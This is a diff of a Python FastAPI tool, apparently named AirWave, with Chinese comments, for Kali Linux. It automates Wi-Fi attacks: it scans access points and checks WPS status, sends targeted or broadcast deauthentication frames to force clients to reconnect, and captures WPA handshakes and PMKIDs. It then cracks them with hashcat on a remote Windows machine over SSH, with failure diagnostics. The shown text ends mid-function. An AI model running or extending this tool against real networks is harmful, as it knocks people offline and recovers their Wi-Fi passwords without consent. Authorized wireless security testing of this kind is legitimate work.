@@ -1,6 +1,6 @@
-﻿#!/usr/bin/env python3
+#!/usr/bin/env python3
 """
-WiFi 测试工具 - Kali 主控端
+AirWave - Kali 主控端
 FastAPI + 内嵌 Web UI，绑定 0.0.0.0:8000
 访问方式：
   - Kali 本地: http://127.0.0.1:8000
@@ -14,6 +14,7 @@ import time
 import json
 import os
 import re
+import select
 from pathlib import Path
 from fastapi import FastAPI
 from fastapi.responses import HTMLResponse, FileResponse
@@ -39,9 +40,13 @@ DEFAULT_CONFIG = {
     "hashcat_path": "C:\\Users\\7950x\\Desktop\\software i like\\wifi_windows_test\\hashcat-6.2.6\\hashcat.exe",
     "hashcat_mask": "?d?d?d?d?d?d?d?d",
     "hashcat_mode": "22000",
+    "hashcat_workload": 2,
+    "hashcat_device": 2,
+    "hashcat_force": True,
+    "wordlist_dir": "",
     "scan_duration": 20,
     "scan_refresh": 2,
-    "scan_continuous": True,
+    "scan_continuous": False,
     "deauth_rounds": 3,
     "deauth_frames": 10,
     "deauth_wait": 18,
@@ -95,10 +100,189 @@ def scp_cmd(cfg: dict) -> list:
 
 
 # ============================================================
+# Windows 节点：字典目录 / 字典预切分 / Hashcat 参数与实时进度
+# ============================================================
+def _win_norm(p: str) -> str:
+    return (p or "").replace("\\", "/")
+
+
+def _hashcat_parts(cfg: dict):
+    hp = _win_norm(cfg.get("hashcat_path", ""))
+    if "/" not in hp:
+        return "", "hashcat.exe"
+    return hp.rsplit("/", 1)[0], hp.rsplit("/", 1)[-1]
+
+
+def _wordlist_dir(cfg: dict) -> str:
+    wd = (cfg.get("wordlist_dir") or "").strip()
+    if wd:
+        return _win_norm(wd).rstrip("/")
+    return _hashcat_parts(cfg)[0].rstrip("/") + "/wordlists"
+
+
+def _ps_quote(s: str) -> str:
+    return "'" + str(s).replace("'", "''") + "'"
+
+
+def list_wordlists(cfg: dict) -> List[Dict[str, Any]]:
+    d = _wordlist_dir(cfg)
+    ps = (f"Get-ChildItem -LiteralPath {_ps_quote(d)} -Filter *.txt -ErrorAction SilentlyContinue "
+          f"| Sort-Object Name | Select-Object Name,Length | ConvertTo-Json -Compress")
+    r = subprocess.run(ssh_cmd(cfg) + [f'powershell -Command "{ps}"'],
+                       capture_output=True, text=True, timeout=40)
+    data = None
+    for line in (r.stdout or "").splitlines():
+        line = line.strip()
+        if line.startswith("{") or line.startswith("["):
+            data = line
+    if not data:
+        return []
+    try:
+        j = json.loads(data)
+    except Exception:
+        return []
+    if isinstance(j, dict):
+        j = [j]
+    out = []
+    for it in j:
+        try:
+            out.append({"name": it.get("Name", ""), "size": int(it.get("Length", 0))})
+        except Exception:
+            continue
+    return [x for x in out if x["name"]]
+
+
+_CHARSET_REGEX = {
+    "digit": r"^[0-9]+$",
+    "lower": r"^[a-z]+$",
+    "upper": r"^[A-Z]+$",
+    "lower_digit": r"^[a-z0-9]+$",
+    "upper_lower_digit": r"^[A-Za-z0-9]+$",
+    "lower_upper_digit_symbol": r"^[A-Za-z0-9!@#$%^&*()_+\-=\[\]{};:,.<>/?|~`]+$",
+    "any": r".*",
+}
+
+
+def filter_wordlist(cfg: dict, name: str, length: int, charset: str) -> Dict[str, Any]:
+    """按长度+字符集预切分字典，输出 filtered_<len>_<charset>.txt"""
+    d = _wordlist_dir(cfg)
+    src = f"{d}/{os.path.basename(name)}"
+    out = f"{d}/filtered_{int(length)}_{charset}.txt"
+    rx = _CHARSET_REGEX.get(charset, r".*")
+    cond = f"$_.Length -eq {int(length)} -and $_ -match {_ps_quote(rx)}"
+    if charset == "lower_digit":
+        cond += " -and $_ -match '[a-z]' -and $_ -match '[0-9]'"
+    ps = (f"Get-Content -LiteralPath {_ps_quote(src)} -ErrorAction Stop "
+          f"| Where-Object {{ {cond} }} "
+          f"| Set-Content -LiteralPath {_ps_quote(out)} -Encoding utf8; "
+          f"@(Get-Content -LiteralPath {_ps_quote(out)} | Measure-Object -Line).Lines")
+    r = subprocess.run(ssh_cmd(cfg) + [f'powershell -Command "{ps}"'],
+                       capture_output=True, text=True, timeout=180)
+    count = None
+    for line in reversed((r.stdout or "").strip().splitlines()):
+        if line.strip().isdigit():
+            count = int(line.strip())
+            break
+    if r.returncode != 0 and count is None:
+        return {"ok": False, "error": ((r.stderr or r.stdout or "").strip()[-300:] or "过滤失败")}
+    return {"ok": True, "path": out, "count": count}
+
+
+def build_hashcat_ps(cfg: dict, hash_rel: str, p: dict) -> str:
+    """按攻击模式拼 Hashcat 命令（mask / dict / hybrid6 / hybrid7）"""
+    d, exe = _hashcat_parts(cfg)
+    mode = (p.get("mode") or "mask").strip()
+    hash_mode = str(p.get("hash_mode") or cfg.get("hashcat_mode", "22000"))
+    mask = (p.get("mask") or cfg.get("hashcat_mask") or "?d?d?d?d?d?d?d?d").strip()
+    charset = (p.get("charset") or "").strip()
+    dict_name = (p.get("dictionary") or "").strip()
+    dict_path = f"{_wordlist_dir(cfg)}/{dict_name}" if dict_name else ""
+    workload = int(p.get("workload") or cfg.get("hashcat_workload", 2) or 2)
+    device = int(p.get("device") or cfg.get("hashcat_device", 2) or 2)
+    force = p.get("force")
+    if force is None:
+        force = bool(cfg.get("hashcat_force", True))
+
+    chars = ""
+    if charset:
+        chars = f" -1 {_ps_quote(charset)}"
+
+    if mode == "dict":
+        if not dict_path:
+            raise ValueError("未选择字典文件")
+        body = f"-a 0 -m {hash_mode} {hash_rel} {_ps_quote(dict_path)}"
+    elif mode == "hybrid6":
+        if not dict_path:
+            raise ValueError("混合模式需要选择字典文件")
+        body = f"-a 6 -m {hash_mode} {hash_rel} {_ps_quote(dict_path)} {_ps_quote(mask)}"
+    elif mode == "hybrid7":
+        if not dict_path:
+            raise ValueError("混合模式需要选择字典文件")
+        body = f"-a 7 -m {hash_mode} {hash_rel} {_ps_quote(mask)} {_ps_quote(dict_path)}"
+    else:
+        body = f"-a 3 -m {hash_mode} {hash_rel} {_ps_quote(mask)}{chars}"
+
+    opts = f" -w {workload} -D {device}" + (" --force" if force else "") + " --potfile-disable --status --status-timer 3"
+    return f"cd {_ps_quote(d)}; .\\{exe} " + body + opts
+
+
+def _parse_hashcat_line(line: str):
+    st = attack_state
+    m = re.search(r"Progress\.*:\s*(\d+)/(\d+)\s*\(([\d.]+)%\)", line)
+    if m:
+        st["progress"] = {"done": int(m.group(1)), "total": int(m.group(2)),
+                          "percent": float(m.group(3))}
+    if "Speed" in line and ":" in line:
+        st["speed"] = line.split(":", 1)[1].strip()
+    if "Recovered" in line and ":" in line:
+        st["recovered"] = line.split(":", 1)[1].strip()
+    if line.strip().startswith("Status") and ":" in line:
+        st["hashcat_status"] = line.split(":", 1)[1].strip()
+
+
+def run_hashcat_stream(cfg: dict, ps_inner: str, timeout: int = 1800) -> str:
+    """SSH 前台跑 Hashcat，逐行读取状态，实时更新 progress/speed"""
+    global attack_state
+    proc = subprocess.Popen(
+        ssh_cmd(cfg) + [f'powershell -Command "{ps_inner.replace(chr(34), chr(92) + chr(34))}"'],
+        stdout=subprocess.PIPE, stderr=subprocess.STDOUT, text=True, bufsize=1,
+    )
+    lines: List[str] = []
+    deadline = time.time() + timeout
+    try:
+        while True:
+            if time.time() > deadline:
+                proc.kill()
+                lines.append("TIMEOUT")
+                break
+            r, _, _ = select.select([proc.stdout], [], [], 1.0)
+            if r:
+                line = proc.stdout.readline()
+                if not line:
+                    if proc.poll() is not None:
+                        break
+                    continue
+                lines.append(line.rstrip())
+                _parse_hashcat_line(line)
+            elif proc.poll() is not None:
+                break
+    finally:
+        try:
+            proc.wait(timeout=5)
+        except Exception:
+            proc.kill()
+    return "\n".join(lines)
+
+
+# ============================================================
 # 全局状态
 # ============================================================
 scan_state: Dict[str, Any] = {"status": "idle", "aps": [], "started_at": None, "duration": 0}
 attack_state: Dict[str, Any] = {"status": "idle", "log": [], "result": None, "target": None}
+ACTIVE_ATTACK_STATES = {
+    "starting", "scanning_clients", "capturing", "converting",
+    "uploading", "cracking",
+}
 state_lock = threading.Lock()
 scan_stop_flag = False
 
@@ -214,28 +398,170 @@ def parse_airodump_csv(csv_file: str):
     return aps, stations
 
 
+# ---- WPS 检测（对 airodump 同时输出的 pcap 跑 wash 离线解析） ----
+_wps_cache: Dict[str, Any] = {}
+_wps_busy = False
+
+
+def _probe_wps_async(pcap_file: str):
+    """wash 放到后台线程跑，避免卡住扫描刷新"""
+    global _wps_busy
+    if _wps_busy:
+        return
+    _wps_busy = True
+    try:
+        probe_wps(pcap_file)
+    finally:
+        _wps_busy = False
+
+
+def parse_wash_json(text: str) -> Dict[str, Any]:
+    out: Dict[str, Any] = {}
+    for line in (text or "").splitlines():
+        line = line.strip()
+        if not line.startswith("{"):
+            continue
+        try:
+            j = json.loads(line)
+        except Exception:
+            continue
+        bssid = str(j.get("bssid") or "").lower()
+        if not bssid:
+            continue
+        ver = j.get("wps_version")
+        ver_map = {16: "1.0", 32: "2.0"}   # wash 内部版本枚举
+        out[bssid] = {
+            "wps": True,   # wash 只输出启用了 WPS 的 AP
+            "wps_version": ver_map.get(ver, str(ver) if ver else ""),
+            "wps_locked": int(j.get("wps_locked") or 0) == 1,
+            "wps_device": str(j.get("wps_device_name") or ""),
+        }
+    return out
+
+
+def probe_wps(pcap_file: str, timeout: int = 12) -> Dict[str, Any]:
+    """把抓包文件复制一份给 wash 解析，返回累计的 WPS 结果缓存"""
+    try:
+        # airodump-ng 的 pcap 输出实际存为 .cap，两种后缀都兼容
+        cand = [pcap_file]
+        if pcap_file.endswith(".pcap"):
+            cand.append(pcap_file[:-5] + ".cap")
+        src = next((p for p in cand if os.path.exists(p) and os.path.getsize(p) > 512), None)
+        if not src:
+            return _wps_cache
+        tmp = "/tmp/wps_probe.cap"
+        subprocess.run(["sudo", "cp", src, tmp], capture_output=True)
+        subprocess.run(["sudo", "chmod", "644", tmp], capture_output=True)
+        r = subprocess.run(["sudo", "wash", "-f", tmp, "-j"],
+                           capture_output=True, text=True, timeout=timeout)
+        _wps_cache.update(parse_wash_json(r.stdout))
+    except Exception:
+        pass
+    return _wps_cache
+
+
+def mon_iface(cfg: dict) -> str:
+    """当前配置的 monitor 接口名"""
+    return (cfg.get("monitor_interface") or "wlan1mon").strip()
+
+
+def ensure_monitor(cfg: dict) -> str:
+    """确保 monitor 接口存在；缺失时尝试创建，全程不动 NetworkManager / wlan0 上网链路"""
+    mon = mon_iface(cfg)
+    if os.path.exists(f"/sys/class/net/{mon}"):
+        return mon
+    base = mon[:-3] if mon.endswith("mon") else mon
+    try:
+        subprocess.run(["sudo", "nmcli", "device", "set", base, "managed", "no"],
+                       capture_output=True, timeout=10)
+        subprocess.run(["sudo", "airmon-ng", "start", base],
+                       capture_output=True, timeout=45)
+        if not os.path.exists(f"/sys/class/net/{mon}"):
+            subprocess.run(["sudo", "iw", "dev", base, "interface", "add", mon, "type", "monitor"],
+                           capture_output=True, timeout=20)
+        subprocess.run(["sudo", "ip", "link", "set", mon, "up"], capture_output=True, timeout=10)
+    except Exception:
+        pass
+    return mon
+
+
+def stop_background_scan(wait_timeout: float = 5.0):
+    """攻击前必须独占 monitor：停掉后台连续扫描，否则两个 airodump 会互相抢频道/抢网卡。"""
+    global scan_stop_flag
+    scan_stop_flag = True
+    subprocess.run(["sudo", "pkill", "-f", "airodump-ng"], capture_output=True)
+    start = time.time()
+    while time.time() - start < wait_timeout:
+        r = subprocess.run(["pgrep", "-f", "airodump-ng"], capture_output=True, text=True)
+        if not r.stdout.strip():
+            break
+        time.sleep(0.5)
+    with state_lock:
+        if scan_state.get("status") in ("scanning", "continuous"):
+            scan_state["status"] = "stopped"
+
+
+def local_wifi_macs(exclude_prefix: str = ""):
+    """本机自己的 WiFi MAC（含上网用的 wlan0），攻击时排除，避免把自己踢下线。"""
+    macs = set()
+    try:
+        for name in os.listdir("/sys/class/net"):
+            if exclude_prefix and name.startswith(exclude_prefix):
+                continue
+            base = f"/sys/class/net/{name}"
+            if not os.path.exists(f"{base}/wireless"):
+                continue
+            try:
+                with open(f"{base}/address") as f:
+                    macs.add(f.read().strip().lower())
+            except Exception:
+                pass
+    except Exception:
+        pass
+    return macs
+
+
 def run_scan(duration: int = 20, continuous: bool = False):
     global scan_state, scan_stop_flag
     scan_stop_flag = False
+    _wps_cache.clear()
     with state_lock:
         scan_state = {"status": "scanning", "aps": [], "started_at": time.time(), "duration": duration, "source": "live", "continuous": continuous}
     start_time = scan_state["started_at"]
 
     try:
+        # 攻击进行中不允许同时扫描：同一块 monitor 上两个 airodump 会互相抢频道
+        with state_lock:
+            _st = attack_state.get("status", "")
+            if _st in ACTIVE_ATTACK_STATES or _st.startswith("deauth_round_"):
+                scan_state = {"status": "error", "aps": [],
+                              "error": "攻击进行中，请等攻击结束后再扫描（同一网卡不能同时抓包）",
+                              "started_at": start_time, "duration": 0}
+                return
         subprocess.run(["sudo", "pkill", "-f", "airodump-ng"], capture_output=True)
         time.sleep(2)
 
         tmp_prefix = "/tmp/wifiscan_tool"
-        subprocess.run(["sudo", "rm", "-f", f"{tmp_prefix}-01.csv"], capture_output=True)
+        # 清掉上一轮的 -01/-02/... 残留，否则 airodump 会新建 -02，wash 找错文件
+        subprocess.run(["sudo", "bash", "-c", "rm -f /tmp/wifiscan_tool-*"], capture_output=True)
+
+        config = load_config()
+        mon = ensure_monitor(config)
+        if not os.path.exists(f"/sys/class/net/{mon}"):
+            with state_lock:
+                scan_state = {"status": "error", "aps": [],
+                              "error": f"monitor 接口 {mon} 不存在，请先用启动向导创建",
+                              "started_at": start_time, "duration": 0}
+            return
 
         proc = subprocess.Popen(
-            ["sudo", "airodump-ng", "wlan1mon", "--band", "ab", "--output-format", "csv", "-w", tmp_prefix],
+            ["sudo", "airodump-ng", mon, "--band", "ab", "--output-format", "csv,pcap", "-w", tmp_prefix],
             stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL,
         )
         # 实时刷新：每隔 refresh_interval 秒读取一次 CSV
-        config = load_config()
         refresh_interval = max(1, int(config.get("scan_refresh", 2)))
         elapsed = 0
+        wps_probed = False
         while True:
             if scan_stop_flag:
                 break
@@ -247,9 +573,19 @@ def run_scan(duration: int = 20, continuous: bool = False):
             # 先复制再解析，避免读到 airodump-ng 正在写入的不完整 CSV
             subprocess.run(["sudo", "cp", csv_file, csv_file + ".rt"], capture_output=True)
             aps_rt, stations_rt = parse_airodump_csv(csv_file + ".rt")
+            # WPS 只解析一次：pcap 会一直变大，反复跑 wash 会越来越慢
+            if not wps_probed and elapsed >= 10:
+                wps_probed = True
+                threading.Thread(target=_probe_wps_async,
+                                 args=(f"{tmp_prefix}-01.cap",), daemon=True).start()
             for ap in aps_rt:
                 ap["clients"] = [s for s in stations_rt if s["bssid"].lower() == ap["bssid"].lower()]
                 ap["client_count"] = len(ap["clients"])
+                wps = _wps_cache.get(ap["bssid"].lower())
+                ap["wps"] = None if not wps else wps.get("wps")
+                ap["wps_version"] = "" if not wps else wps.get("wps_version", "")
+                ap["wps_locked"] = None if not wps else wps.get("wps_locked")
+                ap["wps_device"] = "" if not wps else wps.get("wps_device", "")
             aps_rt.sort(key=lambda x: (x["client_count"] > 0, x["power"]), reverse=True)
             with state_lock:
                 scan_state["aps"] = aps_rt
@@ -270,6 +606,11 @@ def run_scan(duration: int = 20, continuous: bool = False):
         for ap in aps:
             ap["clients"] = [s for s in stations if s["bssid"].lower() == ap["bssid"].lower()]
             ap["client_count"] = len(ap["clients"])
+            wps = _wps_cache.get(ap["bssid"].lower())
+            ap["wps"] = None if not wps else wps.get("wps")
+            ap["wps_version"] = "" if not wps else wps.get("wps_version", "")
+            ap["wps_locked"] = None if not wps else wps.get("wps_locked")
+            ap["wps_device"] = "" if not wps else wps.get("wps_device", "")
 
         aps.sort(key=lambda x: (x["client_count"] > 0, x["power"]), reverse=True)
 
@@ -303,7 +644,198 @@ def run_scan(duration: int = 20, continuous: bool = False):
 # ============================================================
 # 攻击引擎
 # ============================================================
-def run_attack(bssid: str, channel: int, essid: str):
+def _run_cmd(cmd, timeout=60):
+    try:
+        return subprocess.run(cmd, capture_output=True, text=True, timeout=timeout)
+    except Exception:
+        return None
+
+
+def analyze_capture(cap_file: str, bssid: str, station_count: int = 0, client_macs: Optional[list] = None):
+    """统计抓包里的真实内容，用于解释攻击为什么失败（尤其是 EAPOL 缺什么）。"""
+    client_macs = client_macs or []
+    diag = {
+        "cap_file": cap_file, "cap_size": 0, "packets": 0,
+        "eapol_total": 0, "eapol_from_ap": 0, "eapol_from_sta": 0,
+        "station_count": station_count, "clients": client_macs[:6],
+        "hash_total": 0, "pmkid": 0, "eapol_hash": 0, "hc_notes": [],
+    }
+    try:
+        if os.path.exists(cap_file):
+            diag["cap_size"] = os.path.getsize(cap_file)
+    except Exception:
+        pass
+
+    r = _run_cmd(["sudo", "tshark", "-r", cap_file, "-Y", "wlan",
+                  "-T", "fields", "-e", "frame.number"], timeout=60)
+    if r and r.stdout:
+        diag["packets"] = len([x for x in r.stdout.split("\n") if x.strip()])
+
+    r = _run_cmd(["sudo", "tshark", "-r", cap_file, "-Y", "eapol",
+                  "-T", "fields", "-e", "wlan.sa", "-e", "wlan.da"], timeout=60)
+    if r and r.stdout:
+        b = bssid.lower()
+        for line in r.stdout.split("\n"):
+            if not line.strip():
+                continue
+            parts = line.split("\t")
+            sa = (parts[0] if len(parts) > 0 else "").lower()
+            da = (parts[1] if len(parts) > 1 else "").lower()
+            diag["eapol_total"] += 1
+            if sa == b:
+                diag["eapol_from_ap"] += 1
+            elif da == b:
+                diag["eapol_from_sta"] += 1
+
+    # 用 hcxpcapngtool 判定是否真能产出 22000 哈希（PMKID 为 WPA*01，EAPOL 为 WPA*02）
+    hash_out = "/tmp/wifi_diag.22000"
+    _run_cmd(["sudo", "rm", "-f", hash_out], timeout=10)
+    r = _run_cmd(["sudo", "hcxpcapngtool", "-o", hash_out, cap_file], timeout=90)
+    if r:
+        for line in (r.stdout + "\n" + r.stderr).split("\n"):
+            s = line.strip()
+            low = s.lower()
+            if ("missing frames" in low or "no hashes" in low or
+                    "not contain" in low or "written to hash" in low):
+                if s not in diag["hc_notes"] and len(diag["hc_notes"]) < 4:
+                    diag["hc_notes"].append(s)
+    rr = _run_cmd(["sudo", "cat", hash_out], timeout=20)
+    if rr and rr.stdout:
+        for line in rr.stdout.split("\n"):
+            if line.startswith("WPA*01*"):
+                diag["pmkid"] += 1
+                diag["hash_total"] += 1
+            elif line.startswith("WPA*02*"):
+                diag["eapol_hash"] += 1
+                diag["hash_total"] += 1
+    return diag
+
+
+def _watch_airodump(pipe, flag_path: str):
+    """逐行读 airodump 的输出，只记「WPA handshake」标志，避免把几 MB/s 的屏幕刷新写进文件。"""
+    try:
+        for line in iter(pipe.readline, b""):
+            if b"WPA handshake" in line:
+                try:
+                    with open(flag_path, "w") as f:
+                        f.write("1")
+                except Exception:
+                    pass
+    except Exception:
+        pass
+    finally:
+        try:
+            pipe.close()
+        except Exception:
+            pass
+
+
+def eapol_counts(cap_file: str, bssid: str):
+    """返回 (总帧, AP→STA, STA→AP)。只有两个方向都有帧才算真正握手。"""
+    total = ap = sta = 0
+    if not os.path.exists(cap_file):
+        return total, ap, sta
+    r = _run_cmd(["sudo", "tshark", "-r", cap_file, "-Y", "eapol",
+                  "-T", "fields", "-e", "wlan.sa", "-e", "wlan.da"], timeout=60)
+    if not r or not r.stdout:
+        return total, ap, sta
+    b = bssid.lower()
+    for line in r.stdout.split("\n"):
+        if not line.strip():
+            continue
+        parts = line.split("\t")
+        sa = (parts[0] if len(parts) > 0 else "").lower()
+        da = (parts[1] if len(parts) > 1 else "").lower()
+        total += 1
+        if sa == b:
+            ap += 1
+        elif da == b:
+            sta += 1
+    return total, ap, sta
+
+
+def eapol_peer(cap_file: str, bssid: str):
+    """从 AP 发出的 EAPOL 帧里取对端 STA 的 MAC（用于精准 deauth 扫描漏掉的客户端）。"""
+    if not os.path.exists(cap_file):
+        return ""
+    r = _run_cmd(["sudo", "tshark", "-r", cap_file, "-Y", "eapol",
+                  "-T", "fields", "-e", "wlan.sa", "-e", "wlan.da"], timeout=60)
+    if not r or not r.stdout:
+        return ""
+    b = bssid.lower()
+    for line in r.stdout.split("\n"):
+        if not line.strip():
+            continue
+        parts = line.split("\t")
+        sa = (parts[0] if len(parts) > 0 else "").lower()
+        da = (parts[1] if len(parts) > 1 else "").lower()
+        if sa == b and da and da != "ff:ff:ff:ff:ff:ff":
+            return da
+    return ""
+
+
+def build_attack_failure(diag: dict):
+    """把统计翻译成「为什么失败」+「EAPOL 到底缺什么」。"""
+    reasons = []
+    missing = []
+    summary = (
+        f"抓包 {diag['packets']} 帧，EAPOL {diag['eapol_total']} 帧"
+        f"（AP→客户端 {diag['eapol_from_ap']}，客户端→AP {diag['eapol_from_sta']}），"
+        f"关联客户端 {diag['station_count']}，PMKID {diag['pmkid']} 条，"
+        f"可用 hc22000 哈希 {diag['hash_total']} 条。"
+    )
+
+    if diag["packets"] == 0:
+        reasons.append("抓包文件里 0 个 802.11 帧：monitor 接口不在目标频道、接口未 up，或 airodump 没真正启动。")
+
+    if diag["eapol_total"] == 0:
+        if diag["station_count"] == 0:
+            reasons.append("目标 AP 当前 0 个关联客户端：deauth 没有可踢对象，AP 不会自己发起 4 次握手，所以抓不到 EAPOL。")
+        else:
+            reasons.append(f"有 {diag['station_count']} 个关联客户端，但 deauth 后完全没有 EAPOL：客户端没重连，或 deauth 被 PMF/802.11w 忽略。")
+        reasons.append("EAPOL 帧 0 个：完全没有 4 次握手流量。")
+        missing.append("M1 + M2（同一 AP/客户端，至少 2 帧）：现在 0 帧")
+        missing.append("或 M1 携带的 PMKID：现在 0 条")
+    else:
+        if diag["eapol_from_ap"] > 0 and diag["eapol_from_sta"] == 0:
+            reasons.append(
+                f"只抓到 AP 发出的 {diag['eapol_from_ap']} 帧 M1/M3，没有客户端回传的 M2/M4："
+                "客户端没有被踢下线重连（或使用了 PMF 忽略 deauth），握手无法配对。"
+            )
+            missing.append("客户端→AP 的 M2/M4：0 帧（需要它回连才会产生）")
+        elif diag["eapol_from_ap"] == 0 and diag["eapol_from_sta"] > 0:
+            reasons.append("只看到客户端回传的 M2/M4，没有 AP 发出的 M1/M3：抓包可能漏了握手开头。")
+            missing.append("AP→客户端方向的 M1/M3：0 帧")
+        if diag["eapol_total"] < 2:
+            missing.append(f"握手帧不完整：只有 {diag['eapol_total']} 帧，至少需要 M1+M2 两帧")
+
+    if diag["pmkid"] == 0 and diag["eapol_total"] > 0:
+        missing.append("PMKID：0 条（M1 里没带 PMKID，或根本没抓到 M1）")
+    if diag["hash_total"] == 0:
+        missing.append("可用的 hc22000 哈希：0 条")
+
+    advice = [
+        "确认目标 AP 下至少有 1 台真实设备在线（手机/电视/摄像头），没有客户端就无法产生 4 次握手。",
+        "把 deauth 轮数调到 5~8、每轮 15~20 帧，并延长等待到 25 秒，给客户端重连留时间。",
+        "确认抓包频道与目标 AP 实际频道一致（2.4G/5G 同名 AP 的 BSSID 不同）。",
+        "若客户端支持 PMF/802.11w，deauth 会被忽略；这种 AP 只能等自然重连或用 PMKID 主动抓取。",
+    ]
+
+    if diag["hc_notes"]:
+        missing.append("hcxpcapngtool 判定：" + "；".join(diag["hc_notes"][:3]))
+
+    return {
+        "error": reasons[0] if reasons else summary,
+        "reasons": reasons,
+        "missing": missing,
+        "advice": advice,
+        "summary": summary,
+        "diagnosis": diag,
+    }
+
+
+def run_attack(bssid: str, channel: int, essid: str, params: Optional[dict] = None):
+    params = params or {}
     global attack_state
     with state_lock:
         attack_state = {"status": "starting", "log": [], "result": None, "target": {"bssid": bssid, "channel": channel, "essid": essid}}
@@ -311,45 +843,75 @@ def run_attack(bssid: str, channel: int, essid: str):
     client_mac = None
     try:
         config = load_config()
+        # 攻击必须独占 monitor：后台连续扫描的 airodump 会和攻击抓包抢频道
+        log_attack("停止后台扫描，独占 monitor 接口...")
+        stop_background_scan()
+        mon = ensure_monitor(config)
+        if not os.path.exists(f"/sys/class/net/{mon}"):
+            raise RuntimeError(f"monitor 接口 {mon} 不存在，请先用启动向导创建")
 
-        # ---- 阶段1: 扫描客户端 ----
+        # 先把 monitor 固定到目标频道，减少切频道丢包
+        subprocess.run(["sudo", "iw", "dev", mon, "set", "channel", str(channel)],
+                       capture_output=True, timeout=15)
+
+        # ---- 阶段1: 找关联客户端（优先复用刚才扫描结果，省 15 秒） ----
         with state_lock:
             attack_state["status"] = "scanning_clients"
         log_attack(f"目标: {essid} ({bssid}) 频道 {channel}")
-        log_attack("扫描目标频道，寻找关联客户端...")
 
-        tmp_prefix = "/tmp/wifi_attack_scan"
-        subprocess.run(["sudo", "rm", "-f", f"{tmp_prefix}-01.csv"], capture_output=True)
-        proc = subprocess.Popen(
-            ["sudo", "airodump-ng", "wlan1mon", "-c", str(channel), "--bssid", bssid,
-             "--output-format", "csv", "-w", tmp_prefix],
-            stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL,
-        )
-        time.sleep(15)
-        proc.terminate()
-        try:
-            proc.wait(timeout=5)
-        except Exception:
-            proc.kill()
-        time.sleep(2)
-
-        csv_file = f"{tmp_prefix}-01.csv"
-        if os.path.exists(csv_file):
-            result = subprocess.run(["sudo", "cat", csv_file], capture_output=True, text=True)
-            lines = result.stdout.strip().split("\n")
-            in_station = False
-            for line in lines:
-                if line.startswith("Station MAC,"):
-                    in_station = True
-                    continue
-                if in_station and line.strip():
-                    parts = [x.strip() for x in line.split(",")]
-                    if len(parts) >= 6 and parts[0] and parts[5].upper() == bssid.upper():
-                        client_mac = parts[0]
-                        log_attack(f"找到客户端: {client_mac}")
+        station_macs = []
+        cache_age = time.time() - (scan_state.get("started_at") or 0)
+        with state_lock:
+            if cache_age <= 120:
+                for ap in (scan_state.get("aps") or []):
+                    if (ap.get("bssid") or "").lower() == bssid.lower():
+                        station_macs = [c.get("mac") for c in (ap.get("clients") or []) if c.get("mac")]
                         break
+        if station_macs:
+            log_attack(f"复用 {int(cache_age)} 秒前的扫描结果，发现 {len(station_macs)} 个关联客户端: {', '.join(station_macs[:5])}")
+        else:
+            log_attack("扫描目标频道，寻找关联客户端（15 秒）...")
+            tmp_prefix = "/tmp/wifi_attack_scan"
+            subprocess.run(["sudo", "rm", "-f", f"{tmp_prefix}-01.csv"], capture_output=True)
+            proc = subprocess.Popen(
+                ["sudo", "airodump-ng", mon, "-c", str(channel), "--bssid", bssid,
+                 "--output-format", "csv", "-w", tmp_prefix],
+                stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL,
+            )
+            time.sleep(15)
+            proc.terminate()
+            try:
+                proc.wait(timeout=5)
+            except Exception:
+                proc.kill()
+            time.sleep(2)
 
-        if not client_mac:
+            csv_file = f"{tmp_prefix}-01.csv"
+            if os.path.exists(csv_file):
+                result = subprocess.run(["sudo", "cat", csv_file], capture_output=True, text=True)
+                lines = result.stdout.strip().split("\n")
+                in_station = False
+                for line in lines:
+                    if line.startswith("Station MAC,"):
+                        in_station = True
+                        continue
+                    if in_station and line.strip():
+                        parts = [x.strip() for x in line.split(",")]
+                        if len(parts) >= 6 and parts[0] and parts[5].upper() == bssid.upper():
+                            station_macs.append(parts[0])
+
+        # 排除本机自己的 WiFi MAC（wlan0 就是上网/SSH 链路，不能拿它做 deauth 目标）
+        own_macs = local_wifi_macs(mon)
+        skipped = [m for m in station_macs if m.lower() in own_macs]
+        if skipped:
+            station_macs = [m for m in station_macs if m.lower() not in own_macs]
+            log_attack(f"跳过本机 MAC（保护 SSH/上网链路）: {', '.join(skipped[:3])}")
+
+        station_count = len(station_macs)
+        if station_macs:
+            client_mac = station_macs[0]
+            log_attack(f"找到 {station_count} 个关联客户端: {', '.join(station_macs[:5])}")
+        else:
             log_attack("未找到关联客户端，将使用广播 deauth（效果可能较差）")
 
         # ---- 阶段2: 抓包 + 多轮 deauth ----
@@ -358,14 +920,16 @@ def run_attack(bssid: str, channel: int, essid: str):
         log_attack("启动抓包...")
 
         cap_prefix = "/tmp/wifi_attack_cap"
-        subprocess.run(["sudo", "rm", "-f", f"{cap_prefix}-01.cap"], capture_output=True)
+        flag_file = "/tmp/wifi_attack_hs.flag"
+        subprocess.run(["sudo", "rm", "-f", f"{cap_prefix}-01.cap", flag_file], capture_output=True)
 
         proc = subprocess.Popen(
-            ["sudo", "airodump-ng", "wlan1mon", "-c", str(channel), "--bssid", bssid,
+            ["sudo", "airodump-ng", mon, "-c", str(channel), "--bssid", bssid,
              "-w", cap_prefix, "--output-format", "cap"],
-            stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL,
-            preexec_fn=os.setsid,
+            stdout=subprocess.PIPE, stderr=subprocess.DEVNULL,
+            preexec_fn=os.setsid, bufsize=1,
         )
+        threading.Thread(target=_watch_airodump, args=(proc.stdout, flag_file), daemon=True).start()
         time.sleep(5)
 
         rounds = int(config.get("deauth_rounds", 3))
@@ -381,30 +945,38 @@ def run_attack(bssid: str, channel: int, essid: str):
             if client_mac:
                 subprocess.run(
                     ["sudo", "aireplay-ng", "--deauth", str(frames),
-                     "-a", bssid, "-c", client_mac, "wlan1mon"],
+                     "-a", bssid, "-c", client_mac, mon],
                     capture_output=True, timeout=30,
                 )
             else:
                 subprocess.run(
-                    ["sudo", "aireplay-ng", "--deauth", str(frames), "-a", bssid, "wlan1mon"],
+                    ["sudo", "aireplay-ng", "--deauth", str(frames), "-a", bssid, mon],
                     capture_output=True, timeout=30,
                 )
 
-            log_attack(f"等待 {wait_time} 秒，客户端重连中...")
-            time.sleep(wait_time)
-
+            log_attack(f"等待客户端重连（最多 {wait_time} 秒，每 2 秒检查一次握手标志）...")
             cap_file = f"{cap_prefix}-01.cap"
-            if os.path.exists(cap_file):
-                r = subprocess.run(
-                    ["sudo", "tshark", "-r", cap_file, "-Y", "eapol"],
